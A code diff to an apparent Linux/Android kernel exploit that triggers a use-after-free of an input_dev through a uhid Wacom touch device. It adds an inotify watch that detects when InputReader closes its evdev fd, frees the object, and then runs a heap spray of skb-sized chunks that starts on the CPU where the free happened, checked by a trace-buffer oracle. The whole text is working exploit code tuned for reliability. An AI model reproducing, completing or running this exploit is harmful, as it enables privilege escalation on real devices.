@@ -103,10 +103,13 @@ int uhid_destroy(int fd)
 }
 
 /* Drain the uhid out-queue and answer the reports the driver asks for.  A
- * create2 request that is never pumped can time out inside the driver. */
+ * create2 request that is never pumped can time out inside the driver.
+ * Returns early once UHID_START arrived and the queue is empty: the driver
+ * has bound the device, so waiting out the rest of the budget is pure delay. */
 static void uhid_pump(int fd, long ms)
 {
     long deadline = now_ms() + ms;
+    int started = 0;
 
     while (now_ms() < deadline) {
         struct uhid_event ev, rep;
@@ -114,12 +117,16 @@ static void uhid_pump(int fd, long ms)
 
         n = read(fd, &ev, sizeof(ev));
         if (n < 0 && (errno == EAGAIN || errno == EWOULDBLOCK)) {
+            if (started)
+                return;
             usleep(5000);
             continue;
         }
         if (n <= 0)
             continue;
-        if (ev.type == UHID_GET_REPORT) {
+        if (ev.type == UHID_START) {
+            started = 1;
+        } else if (ev.type == UHID_GET_REPORT) {
             memset(&rep, 0, sizeof(rep));
             rep.type = UHID_GET_REPORT_REPLY;
             rep.u.get_report_reply.id = ev.u.get_report.id;
@@ -271,6 +278,104 @@ int touch_hold(const char *node)
         return -1;
     }
     return fd;
+}
+
+/*
+ * Close-watch on the touch evdev inode.  The evdev node disappears when the
+ * uhid device is destroyed, but the inode stays alive through our held fd;
+ * when InputReader closes its own fd the VFS emits IN_CLOSE_NOWRITE to this
+ * watch.  That is an event-driven replacement for a fixed 150 ms sleep: as
+ * soon as the close arrives our fd is the last reference and close(ev_fd)
+ * frees the input_dev in this context.
+ */
+struct evdev_close_watch {
+    int fd;
+    int wd;
+};
+
+static int evdev_watch_open(struct evdev_close_watch *w, const char *path)
+{
+    w->fd = inotify_init1(IN_NONBLOCK | IN_CLOEXEC);
+    w->wd = -1;
+    if (w->fd < 0)
+        return -1;
+    w->wd = inotify_add_watch(w->fd, path,
+                              IN_CLOSE_WRITE | IN_CLOSE_NOWRITE);
+    if (w->wd < 0) {
+        close(w->fd);
+        w->fd = -1;
+        return -1;
+    }
+    return 0;
+}
+
+static int evdev_watch_drain(struct evdev_close_watch *w)
+{
+    char buf[4096];
+    int closes = 0;
+
+    for (;;) {
+        ssize_t n = read(w->fd, buf, sizeof(buf));
+        char *q;
+
+        if (n <= 0)
+            break;
+        for (q = buf; q < buf + n;) {
+            struct inotify_event *e = (struct inotify_event *)q;
+
+            if (e->mask & (IN_CLOSE_WRITE | IN_CLOSE_NOWRITE))
+                closes++;
+            q += sizeof(*e) + e->len;
+        }
+    }
+    return closes;
+}
+
+/* Wait up to timeout_ms for InputReader to close its fd.  Once close events
+ * start arriving, give further holders a short silence window (20 ms of
+ * quiet, 100 ms cap) so a second fd cannot be missed. */
+static int evdev_watch_wait(struct evdev_close_watch *w, long timeout_ms)
+{
+    long deadline = now_ms() + timeout_ms;
+    int closes = 0;
+
+    while (now_ms() < deadline && !closes) {
+        struct pollfd p = { .fd = w->fd, .events = POLLIN };
+        long left = deadline - now_ms();
+
+        if (left < 0)
+            left = 0;
+        if (poll(&p, 1, (int)left) <= 0)
+            break;
+        closes = evdev_watch_drain(w);
+    }
+    if (closes) {
+        long gdl = now_ms() + 100;
+
+        while (now_ms() < gdl) {
+            struct pollfd p = { .fd = w->fd, .events = POLLIN };
+            long left = gdl - now_ms();
+
+            if (left > 20)
+                left = 20;
+            if (poll(&p, 1, (int)left) <= 0)
+                break;
+            if (!evdev_watch_drain(w))
+                break;
+        }
+    }
+    return closes;
+}
+
+static void evdev_watch_close(struct evdev_close_watch *w)
+{
+    if (w->fd >= 0) {
+        if (w->wd >= 0)
+            (void)inotify_rm_watch(w->fd, w->wd);
+        close(w->fd);
+        w->fd = -1;
+        w->wd = -1;
+    }
 }
 
 int wacom_pad_mute(int pad_fd)
@@ -425,9 +530,10 @@ static void build_chain_dev(unsigned char *buf, size_t len,
     memcpy(buf + IDEV_VALS, &vals, 8);
 }
 
-/* Push `count` skb-sized chunks across the allowed CPUs. */
+/* Push `count` skb-sized chunks across the allowed CPUs, starting with the
+ * CPU that just freed the input_dev so its per-CPU freelist is claimed first. */
 static void spray_fire(unsigned long long vals_target, int syn_zero, int count,
-                       unsigned long long chain_base)
+                       unsigned long long chain_base, int first_cpu)
 {
     unsigned char *buf = malloc(SPRAY_LEN);
     cpu_set_t saved, one;
@@ -444,7 +550,10 @@ static void spray_fire(unsigned long long vals_target, int syn_zero, int count,
         return;
     }
     per_cpu = count / 8 > 0 ? count / 8 : 1;
-    for (int c = 0; c < 8; c++) {
+    if (first_cpu < 0 || first_cpu >= 8)
+        first_cpu = 0;
+    for (int n = 0; n < 8; n++) {
+        int c = (first_cpu + n) & 7;
         if (!CPU_ISSET(c, &saved))
             continue;
         CPU_ZERO(&one);
@@ -477,6 +586,7 @@ static unsigned long long uaf_arm_ex(unsigned long long target, int syn_zero,
     unsigned long long dev = 0;
     unsigned char *raw = malloc(4u << 20);
     int ncand = 0;
+    struct evdev_close_watch ecw = { .fd = -1, .wd = -1 };
 
     if (!raw) {
         wlog("[!] uaf: out of memory\n");
@@ -487,9 +597,10 @@ static unsigned long long uaf_arm_ex(unsigned long long target, int syn_zero,
         free(raw);
         return 0;
     }
-    /* Every allocation, the free and the reclaim must happen on the CPU whose
-     * per-CPU trace buffer is read back below. */
-    pin_cpu(0);
+    /* No fixed CPU pin: the oracle reads every per-CPU trace buffer, and
+     * pinning to CPU 0 parks the whole store on a little core (~50x slower
+     * syscalls on this device).  The spray starts on the CPU recorded right
+     * after close(ev_fd), where the free actually happened. */
     trace_start();
     if (wacom_touch_create(&touch_fd, node, sizeof(node)) != 0)
         goto traced;
@@ -514,6 +625,8 @@ static unsigned long long uaf_arm_ex(unsigned long long target, int syn_zero,
     ev_fd = touch_hold(node);
     if (ev_fd < 0)
         goto out;
+    if (evdev_watch_open(&ecw, node) != 0)
+        wlog("[!] uaf: close watch unavailable, using fixed wait\n");
 
     /* Dangling-but-alive: the pad keeps this pointer, we keep the object. */
     if (uhid_destroy(touch_fd) != 0) {
@@ -523,13 +636,25 @@ static unsigned long long uaf_arm_ex(unsigned long long target, int syn_zero,
     close(touch_fd);
     touch_fd = -1;
 
-    /* Let InputReader drop its own reference so ours is the last one. */
-    usleep(150000);
+    /* Wait until InputReader drops its own reference so ours is the last one.
+     * The close-watch returns as soon as that fd closes; if inotify is
+     * unavailable or the close does not arrive within the budget, keep the
+     * old fixed wait.  Either way the oracle rejects the attempt if the free
+     * did not happen in this context. */
+    if (ecw.fd >= 0) {
+        (void)evdev_watch_wait(&ecw, 150);
+        evdev_watch_close(&ecw);
+    } else {
+        usleep(150000);
+    }
     close(ev_fd);
     ev_fd = -1;                      /* kfree(input_dev) on this CPU */
+    {
+        int free_cpu = sched_getcpu();
 
-    trace_start();
-    spray_fire(target, syn_zero, spray_count, chain_base);
+        trace_on();
+        spray_fire(target, syn_zero, spray_count, chain_base, free_cpu);
+    }
     usleep(20000);
     trace_stop();
     {
@@ -560,6 +685,7 @@ traced:
      * running. */
     trace_stop();
 out:
+    evdev_watch_close(&ecw);
     if (ev_fd >= 0)
         close(ev_fd);
     if (touch_fd >= 0) {
